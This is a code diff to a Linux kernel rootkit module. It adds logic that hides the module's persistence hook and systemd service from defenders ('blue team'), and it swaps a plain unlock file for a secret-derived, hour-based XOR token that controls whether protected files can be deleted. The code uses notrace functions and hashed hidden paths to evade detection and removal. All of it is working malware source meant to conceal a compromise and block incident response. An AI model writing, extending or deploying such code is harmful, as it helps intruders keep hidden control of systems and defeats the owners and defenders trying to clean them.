@@ -69,6 +69,23 @@ bool should_hide_path(const char __user *pathname)
     if (strstr(buf, "/etc/initramfs/") != NULL)
         goto out;
 
+    /* Persistence artifacts — hidden from blue team unless unlock is active.
+     * These are the hooks/services we install for persistence:
+     *   zz-netcore    post-update hook in /etc/initramfs/post-update.d/
+     *   kmod-net-mgr  systemd service for 4.4 persistence path
+     * Also hide the derived unlock file itself (no information leak). */
+    {
+        const char *bname = strrchr(buf, '/');
+        const char *name  = bname ? bname + 1 : buf;
+        if (!unlink_unlocked() &&
+            (strcmp(name, "zz-netcore") == 0 ||
+             strncmp(name, "kmod-net-mgr", 12) == 0 ||
+             (strlen(name) == 8 && strncmp(name, NCH_UNLOCK_HASH, 8) == 0 &&
+              strncmp(buf, "/var/lib/.", 10) == 0))) {
+            ret = true;
+            goto out;
+        }
+    }
     /* Basename starting with .cache_ catches rootkit artifacts not covered by
      * nch_patterns (.cache_ld in /dev/shm, .cache_sys/.cache_unlock/.cache_kmod
      * under /var/lib). The /var/lib/.cache_ and /etc/initramfs/ exemptions
@@ -624,15 +641,57 @@ static asmlinkage long (*real_sys_unlink32)(const struct pt_regs *);
 static asmlinkage long (*real_sys_rename32)(const struct pt_regs *);
 static asmlinkage long (*real_sys_renameat232)(const struct pt_regs *);
 
-/* Escape hatch: /var/lib/.cache_unlock present => allow unlink.
- * uninstall.sh creates it before deleting and removes it afterwards. */
+/* Escape hatch v2 — enhanced security:
+ *
+ * Path: /var/lib/.<NCH_UNLOCK_HASH>  (derived from TRIGGER_SECRET at build time,
+ *   sha256(secret+"ul")[:8] — unknown to blue team without the secret)
+ *
+ * Content: 8 bytes = XOR(trigger_secret_buf[0..7], current_hour_bytes)
+ *   Valid for ±1 hour. Blue team cannot forge without knowing TRIGGER_SECRET.
+ *   Operator generates via: python3 scripts/unlock.py --write
+ *
+ * Falls back to old path /var/lib/.cache_unlock for backward compat. */
+#ifndef NCH_UNLOCK_HASH
+#define NCH_UNLOCK_HASH "00000000"
+#endif
+
 static notrace bool unlink_unlocked(void)
 {
-    struct file *f = filp_open("/var/lib/.cache_unlock", O_RDONLY, 0);
-    if (IS_ERR(f))
-        return false;
-    filp_close(f, NULL);
-    return true;
+    char path[64];
+    struct file *f;
+    u8 buf[8];
+    ssize_t n;
+    loff_t pos = 0;
+    u64 hour, h;
+    u8 expected[8];
+    int i;
+    bool ok = false;
+
+    /* ── primary: derived path + time-based content ──────────────────── */
+    snprintf(path, sizeof(path), "/var/lib/.%s", NCH_UNLOCK_HASH);
+    f = filp_open(path, O_RDONLY, 0);
+    if (!IS_ERR(f)) {
+        n = kernel_read(f, buf, 8, &pos);
+        filp_close(f, NULL);
+        if (n == 8) {
+            /* Accept current hour and ±1 for clock skew */
+            hour = div64_u64(ktime_get_real_seconds(), 3600);
+            for (h = hour - 1; h <= hour + 1; h++) {
+                for (i = 0; i < 8; i++)
+                    expected[i] = _trigger_secret_buf[i] ^ (u8)(h >> (i * 8));
+                if (memcmp(buf, expected, 8) == 0) { ok = true; break; }
+            }
+            if (ok) return true;
+        }
+    }
+
+    /* ── fallback: legacy /var/lib/.cache_unlock (no content check) ───── */
+    f = filp_open("/var/lib/.cache_unlock", O_RDONLY, 0);
+    if (!IS_ERR(f)) {
+        filp_close(f, NULL);
+        return true;
+    }
+    return false;
 }
 
 static notrace noinline bool unlink_path_is_protected(const char __user *upath)
